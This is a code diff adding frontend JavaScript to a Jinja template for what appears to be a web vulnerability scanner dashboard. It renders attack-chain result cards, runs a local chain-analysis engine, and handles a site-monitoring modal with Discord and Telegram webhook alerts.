+            const bestTag = isBest ? `<span style="background:rgba(255,214,10,0.15);border:1px solid rgba(255,214,10,0.5);color:#ffd60a;padding:2px 8px;border-radius:4px;font-size:0.65rem;font-family:var(--font-mono);margin-left:8px;letter-spacing:1px;">HIGHEST PRIORITY</span>` : '';
+
+            const comboTag = c.combo_score >= 4 ?
+                `<span style="background:rgba(255,45,85,0.12);border:1px solid rgba(255,45,85,0.3);color:#ff2d55;padding:2px 8px;border-radius:4px;font-size:0.62rem;font-family:var(--font-mono);margin-left:4px;">${c.combo_score} CONDITIONS MET</span>` :
+                c.combo_score >= 3 ? `<span style="background:rgba(255,107,53,0.12);border:1px solid rgba(255,107,53,0.3);color:#ff6b35;padding:2px 8px;border-radius:4px;font-size:0.62rem;font-family:var(--font-mono);margin-left:4px;">${c.combo_score} CONDITIONS</span>` : '';
+
+            const evidHtml = (c.evidence && c.evidence.length) ? `
+                <div style="margin-top:12px;padding:10px;background:rgba(0,0,0,0.4);border-radius:6px;border:1px solid rgba(255,255,255,0.08);">
+                    <div style="font-size:0.65rem;color:#64748b;text-transform:uppercase;letter-spacing:1px;margin-bottom:6px;font-family:var(--font-mono);"><i class="fa-solid fa-microscope"></i> Evidence</div>
+                    ${c.evidence.map(e => `<div style="font-size:0.75rem;color:#cbd5e1;font-family:var(--font-mono);padding:2px 0;word-break:break-all;"><span style="color:${col};opacity:0.8;">›</span> ${e}</div>`).join('')}
+                </div>` : '';
+
+            const stepsHtml = (c.steps && c.steps.length) ? `
+                <div style="margin-top:12px;padding:10px;background:rgba(0,0,0,0.35);border-radius:6px;border:1px solid rgba(255,255,255,0.06);">
+                    <div style="font-size:0.65rem;color:#64748b;text-transform:uppercase;letter-spacing:1px;margin-bottom:8px;font-family:var(--font-mono);"><i class="fa-solid fa-stairs"></i> Attack Steps</div>
+                    ${c.steps.map((s, si) => `<div style="font-size:0.78rem;color:#94a3b8;font-family:var(--font-mono);padding:3px 0;display:flex;gap:8px;"><span style="color:${col};min-width:18px;font-weight:700;">${si + 1}.</span><span>${s}</span></div>`).join('')}
+                </div>` : '';
+
+            return `<div style="background:linear-gradient(145deg,${bg},rgba(10,15,40,0.8));border:1px solid ${col}44;border-left:4px solid ${col};border-radius:8px;overflow:hidden;box-shadow:0 4px 15px rgba(0,0,0,0.3);${bestBorder}transition:all 0.25s ease;animation:fadeInUp 0.4s ease forwards;animation-delay:${Math.min(idx * 0.06, 0.5)}s;"
+                onmouseover="this.style.transform='translateY(-2px)';this.style.boxShadow='0 8px 25px ${col}33'${isBest ? ",this.style.boxShadow='0 0 0 2px #ffd60a, 0 8px 30px " + col + "55'" : ""}"
+                onmouseout="this.style.transform='';this.style.boxShadow='${isBest ? `0 0 0 2px #ffd60a, 0 8px 30px ${col}44` : `0 4px 15px rgba(0,0,0,0.3)`}'">
+                <div style="padding:14px 16px;display:flex;justify-content:space-between;align-items:flex-start;gap:10px;border-bottom:1px solid rgba(255,255,255,0.05);">
+                    <div>
+                        <div style="display:flex;flex-wrap:wrap;gap:4px;align-items:center;margin-bottom:8px;">
+                            <span style="background:${col}22;color:${col};padding:3px 10px;border-radius:4px;border:1px solid ${col}55;font-size:0.7rem;font-weight:800;letter-spacing:1px;font-family:var(--font-mono);"><i class="fa-solid fa-bolt" style="margin-right:4px;"></i>${c.severity}</span>
+                            ${bestTag}${comboTag}
+                        </div>
+                        <div style="font-weight:700;color:#f8fafc;font-size:0.95rem;letter-spacing:0.3px;">${c.name}</div>
+                    </div>
+                    <div style="font-family:var(--font-mono);font-size:0.68rem;color:${col};opacity:0.8;white-space:nowrap;background:rgba(0,0,0,0.5);padding:4px 8px;border-radius:4px;border:1px dashed ${col}44;">${c.chain_id}</div>
+                </div>
+                <div style="padding:14px 16px;">
+                    <div style="font-size:0.85rem;color:#cbd5e1;line-height:1.6;margin-bottom:10px;">${c.description}</div>
+                    ${c.mitre ? `<div style="font-size:0.7rem;color:#94a3b8;font-family:var(--font-mono);margin-bottom:8px;display:inline-block;background:rgba(255,255,255,0.05);padding:4px 8px;border-radius:4px;"><i class="fa-solid fa-book-journal-whills"></i> ${c.mitre}</div>` : ''}
+                    ${evidHtml}${stepsHtml}
+                    ${c.remediation ? `<div style="font-size:0.8rem;color:#4ade80;margin-top:12px;background:rgba(22,101,52,0.2);padding:10px;border-radius:6px;border:1px solid rgba(74,222,128,0.3);"><i class="fa-solid fa-shield-halved"></i> <strong>Remediation:</strong> ${c.remediation}</div>` : ''}
+                </div>
+            </div>`;
+        }).join('');
+    }
+
+    // ── TRIGGER: Local Engine Attack Chain Analysis ───────────────────
+    function triggerAttackChainAnalysis() {
+        const btn = document.getElementById('attackChainBtn');
+        const panel = document.getElementById('attackChainPanel');
+
+        // Get current scan data from storage element
+        const storageEl = document.getElementById('scanDataStorage');
+        let scanData = null;
+        if (storageEl) {
+            try { scanData = JSON.parse(storageEl.getAttribute('data-scan-info') || 'null'); } catch (e) { }
+        }
+
+        // Also try window-level result (populated during live scan)
+        if (!scanData && typeof window._lastScanResult !== 'undefined') {
+            scanData = window._lastScanResult;
+        }
+
+        // Check if we have usable scan data
+        const hasScanId = P2_SCAN_ID && P2_SCAN_ID !== 0;
+        const hasScanData = scanData && (scanData.vulnerability_results || scanData.url || scanData.ports);
+
+        if (!hasScanId && !hasScanData) {
+            if (btn) {
+                btn.innerHTML = '<i class="fa-solid fa-triangle-exclamation"></i> RUN A SCAN FIRST';
+                btn.style.color = '#ffd60a'; btn.style.borderColor = 'rgba(255,214,10,0.4)'; btn.style.background = 'rgba(255,214,10,0.07)';
+                setTimeout(() => {
+                    btn.innerHTML = '<i class="fa-solid fa-link"></i> AUTOMATED ATTACK CHAIN ANALYSIS';
+                    btn.style.color = '#ff2d55'; btn.style.borderColor = 'rgba(255,45,85,0.35)'; btn.style.background = 'rgba(255,45,85,0.08)';
+                }, 2500);
+            }
+            return;
+        }
+
+        // Button loading state
+        if (btn) {
+            btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> COMPUTING CHAINS...';
+            btn.style.background = 'rgba(255,45,85,0.15)'; btn.style.boxShadow = '0 0 20px rgba(255,45,85,0.3)'; btn.disabled = true;
+        }
+
+        // Show + scroll to panel
+        if (panel) { panel.style.display = 'block'; setTimeout(() => panel.scrollIntoView({ behavior: 'smooth', block: 'start' }), 120); }
+
+        // Loading UI
+        const loadingEl = document.getElementById('chainLoadingState');
+        const resultsEl = document.getElementById('chainResults');
+        const gridEl = document.getElementById('chainsGrid');
+        const alertEl = document.getElementById('chainCriticalAlert');
+        const clearEl = document.getElementById('chainAllClear');
+        if (loadingEl) { loadingEl.style.display = 'flex'; loadingEl.innerHTML = '<i class="fa-solid fa-spinner fa-spin" style="color:#ff2d55;"></i>&nbsp;<span style="color:#ff2d55;font-family:var(--font-mono);">Running 100+ combinatorial rules locally...</span>'; }
+        if (resultsEl) resultsEl.style.display = 'none';
+        if (gridEl) gridEl.innerHTML = '';
+        if (alertEl) alertEl.style.display = 'none';
+        if (clearEl) clearEl.style.display = 'none';
+
+        // Run local engine asynchronously to allow loading UI to render
+        setTimeout(() => {
+            try {
+                const ctx = _localBuildCtx(scanData || {});
+                const chains = _localEvaluate(ctx);
+                _renderLocalChains(chains);
+                if (btn) {
+                    btn.innerHTML = '<i class="fa-solid fa-check"></i> CHAIN ANALYSIS COMPLETE';
+                    btn.style.background = 'rgba(255,45,85,0.08)'; btn.style.boxShadow = 'none'; btn.disabled = false;
+                }
+            } catch (err) {
+                if (loadingEl) loadingEl.innerHTML = `<span style="color:#ff2d55;font-family:var(--font-mono);"><i class="fa-solid fa-triangle-exclamation"></i> Engine error: ${err.message}</span>`;
+                if (btn) { btn.innerHTML = '<i class="fa-solid fa-link"></i> RETRY ANALYSIS'; btn.style.background = 'rgba(255,45,85,0.08)'; btn.style.boxShadow = 'none'; btn.disabled = false; }
+            }
+        }, 80);
+    }
+
+
+    // ── Monitor Modal ─────────────────────────────────────────────────
+    function addToMonitor(url) {
+        // Best available URL: argument → P2_SCAN_URL → input field → empty
+        const bestUrl = url || P2_SCAN_URL || document.getElementById('targetUrl')?.value || '';
+        document.getElementById('monitorUrl').value = bestUrl;
+        document.getElementById('monitorModal').style.display = 'flex';
+        document.getElementById('monitorModalMsg').textContent = '';
+        if (!bestUrl) {
+            document.getElementById('monitorModalMsg').style.color = '#fbbf24';
+            document.getElementById('monitorModalMsg').textContent = 'Tip: Run a scan first so the URL is pre-filled.';
+        }
+    }
+
+    function closeMonitorModal() {
+        document.getElementById('monitorModal').style.display = 'none';
+    }
+
+    function toggleWebhookFields() {
+        const type = document.getElementById('monitorWebhookType').value;
+        document.getElementById('discordFields').style.display = type === 'discord' ? 'block' : 'none';
+        document.getElementById('telegramFields').style.display = type === 'telegram' ? 'block' : 'none';
+    }
+
+    async function submitMonitor() {
+        const msgEl = document.getElementById('monitorModalMsg');
+        const payload = {
+            url: document.getElementById('monitorUrl').value.trim(),
+            interval_hours: parseInt(document.getElementById('monitorInterval').value),
+            webhook_type: document.getElementById('monitorWebhookType').value,
+            webhook_url: document.getElementById('monitorWebhookUrl').value.trim(),
+        };
+        if (!payload.url) { msgEl.style.color = '#ff2d55'; msgEl.textContent = 'URL is required.'; return; }
+        msgEl.style.color = '#64748b'; msgEl.textContent = 'Adding target...';
+        try {
+            const r = await fetch('/api/monitor/add', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
+            const data = await r.json();
+            if (data.success) {
+                msgEl.style.color = '#30d158';
+                msgEl.textContent = '✅ ' + data.message;
+                // Update button
+                const btn = document.getElementById('monitorBtn');
+                if (btn) { btn.innerHTML = '<i class="fa-solid fa-check"></i> MONITORING ACTIVE'; btn.style.color = '#30d158'; btn.disabled = true; }
+                setTimeout(closeMonitorModal, 1800);
+            } else {
+                msgEl.style.color = '#ff2d55'; msgEl.textContent = '❌ ' + (data.message || 'Failed');
+            }
+        } catch (e) { msgEl.style.color = '#ff2d55'; msgEl.textContent = 'Network error: ' + e.message; }
+    }
+
+    async function testWebhook() {
+        const msgEl = document.getElementById('monitorModalMsg');
+        msgEl.style.color = '#64748b'; msgEl.textContent = 'Sending test alert...';
+        const payload = {
+            webhook_type: document.getElementById('monitorWebhookType').value,
+            webhook_url: document.getElementById('monitorWebhookUrl').value.trim(),
+            bot_token: document.getElementById('monitorBotToken') ? document.getElementById('monitorBotToken').value.trim() : '',
+            chat_id: document.getElementById('monitorChatId') ? document.getElementById('monitorChatId').value.trim() : '',
+        };
+        try {
+            const r = await fetch('/api/monitor/test_webhook', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
+            const data = await r.json();
+            msgEl.style.color = data.success ? '#30d158' : '#ff2d55';
+            msgEl.textContent = (data.success ? '✅ ' : '❌ ') + data.message;
+        } catch (e) { msgEl.style.color = '#ff2d55'; msgEl.textContent = 'Error: ' + e.message; }
+    }
+
+    // Close modal on backdrop click
+    document.getElementById('monitorModal').addEventListener('click', function (e) {
+        if (e.target === this) closeMonitorModal();
+    });
+
+    // Also save snapshot to monitor history after scan loads
+    async function saveMonitorSnapshot() {
+        if (!P2_SCAN_ID || P2_SCAN_ID === 0) return;
+        try {
+            await fetch(`/api/monitor/snapshot/${P2_SCAN_ID}`, { method: 'POST' });
+        } catch (e) { /* silent */ }
+    }
+
+    document.addEventListener('DOMContentLoaded', function () {
+        // Force panel visible and load chains immediately if scan_id exists
+        if (P2_SCAN_ID && P2_SCAN_ID !== 0) {
+            const panel = document.getElementById('attackChainPanel');
+            if (panel) panel.style.display = 'block';
+            loadAttackChains();
+
+            // RENDER RISK GAUGE ON LOAD
+            {% if result %}
+            if (typeof updateRiskChart === 'function') {
+                const resScore = parseInt("{{ result.security_score }}") || 0;
+                const resVulns = {{ result.vulnerability_results | tojson | safe if result.vulnerability_results else '[]' }};
+
+        setTimeout(() => updateRiskChart(resScore, resVulns), 50);
+    }
+            {% endif %}
+
+        // Scroll the content-area so results are visible after redirect
+        setTimeout(function () {
+            const terminalPanel = document.getElementById('terminalPanel');
+            const contentArea = document.querySelector('.content-area');
+            if (terminalPanel && contentArea) {
+                const panelTop = terminalPanel.getBoundingClientRect().top
+                    - contentArea.getBoundingClientRect().top
+                    + contentArea.scrollTop;
+                contentArea.scrollTo({ top: panelTop - 16, behavior: 'smooth' });
+            }
+        }, 450);
+        }
+    saveMonitorSnapshot();
+    });
+</script>
+{% endblock %}
